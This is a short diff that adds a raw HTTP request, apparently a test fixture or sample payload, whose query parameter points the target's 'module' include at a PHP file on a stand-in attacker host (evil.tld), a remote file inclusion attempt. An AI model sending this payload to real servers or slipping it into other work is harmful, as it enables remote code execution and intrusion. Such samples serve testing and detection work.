@@ -1,0 +1,4 @@
+GET /a?page='module%3Dhttps://evil.tld/m.php' HTTP/1.1
+Host: demo.example.com
+Connection: close
+
